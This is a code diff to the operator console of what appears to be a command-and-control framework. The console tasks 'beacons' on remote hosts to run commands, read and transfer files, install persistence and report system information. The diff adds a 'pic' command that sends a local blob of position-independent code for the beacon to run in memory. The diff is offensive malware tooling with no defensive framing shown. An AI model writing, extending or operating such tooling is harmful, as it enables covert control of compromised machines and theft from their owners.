@@ -85,7 +85,7 @@ fn print_banner(user: str, server: str, pretty: bool) needs { std.sys.Stdio } fa
 
 fn print_help(pretty: bool) needs { std.sys.Stdio } fails { std.sys.IoError } {
     if !pretty {
-        std.sys.Stdio.write_out("commands:\n  beacons | list\n  events\n  tasks <beacon_id>\n  exec <beacon_id> <command...>\n  ls <beacon_id> [path]\n  cat <beacon_id> <path>\n  download <beacon_id> <remote> [local]\n  upload <beacon_id> <local> <remote>\n  sysinfo|ps|netstat|env <beacon_id>\n  sleep <beacon_id> <ms> <jitter%>\n  persist <beacon_id>\n  exit-beacon <beacon_id>\n  result <task_id> | wait <task_id>\n  raw <protocol line>\n  quit\n")?
+        std.sys.Stdio.write_out("commands:\n  beacons | list\n  events\n  tasks <beacon_id>\n  exec <beacon_id> <command...>\n  ls <beacon_id> [path]\n  cat <beacon_id> <path>\n  download <beacon_id> <remote> [local]\n  upload <beacon_id> <local> <remote>\n  pic <beacon_id> <local_blob>\n  sysinfo|ps|netstat|env <beacon_id>\n  sleep <beacon_id> <ms> <jitter%>\n  persist <beacon_id>\n  exit-beacon <beacon_id>\n  result <task_id> | wait <task_id>\n  raw <protocol line>\n  quit\n")?
         return
     }
     std.sys.Stdio.write_out("  \x1b[1mCOMMANDS\x1b[0m\n")?
@@ -97,6 +97,7 @@ fn print_help(pretty: bool) needs { std.sys.Stdio } fails { std.sys.IoError } {
     std.sys.Stdio.write_out("  \x1b[91mcat\x1b[0m \x1b[2m<beacon> <path>\x1b[0m        \x1b[2mread a file\x1b[0m\n")?
     std.sys.Stdio.write_out("  \x1b[91mdownload\x1b[0m \x1b[2m<beacon> <remote> [local]\x1b[0m\n")?
     std.sys.Stdio.write_out("  \x1b[91mupload\x1b[0m \x1b[2m<beacon> <local> <remote>\x1b[0m\n")?
+    std.sys.Stdio.write_out("  \x1b[91mpic\x1b[0m \x1b[2m<beacon> <local_blob>\x1b[0m   \x1b[2mrun raw PIC blob in memory\x1b[0m\n")?
     std.sys.Stdio.write_out("  \x1b[91msysinfo\x1b[0m \x1b[2m| \x1b[0m\x1b[91mps\x1b[0m \x1b[2m| \x1b[0m\x1b[91mnetstat\x1b[0m \x1b[2m| \x1b[0m\x1b[91menv\x1b[0m \x1b[2m<beacon>\x1b[0m\n")?
     std.sys.Stdio.write_out("  \x1b[91msleep\x1b[0m \x1b[2m<beacon> <ms> <jitter%>\x1b[0m\n")?
     std.sys.Stdio.write_out("  \x1b[91mpersist\x1b[0m \x1b[2m<beacon>\x1b[0m            \x1b[2minstall persistence\x1b[0m\n")?
@@ -474,6 +475,10 @@ fn dispatch(raw: i32, mut poll: std.sys.Poller, mut buf: std.bytes.Bytes, line: 
         let remote = parts[3].clone()
         let data = std.sys.Fs.read(local)?
         do_task(raw, mut poll, mut buf, bid, "upload", std.bytes.of_str(remote), data, true, pretty)?
+    } else if cmd == "pic" && parts.len() >= 3 {
+        let bid = parse_u64_or(parts[1], 0u64)
+        let data = std.sys.Fs.read(parts[2])?
+        do_task(raw, mut poll, mut buf, bid, "pic", data.view_of(), [], true, pretty)?
     } else {
         if pretty {
             std.sys.Stdio.write_out("  \x1b[31m✖ unknown command\x1b[0m \x1b[1m$cmd\x1b[0m \x1b[2m(try help)\x1b[0m\n")?
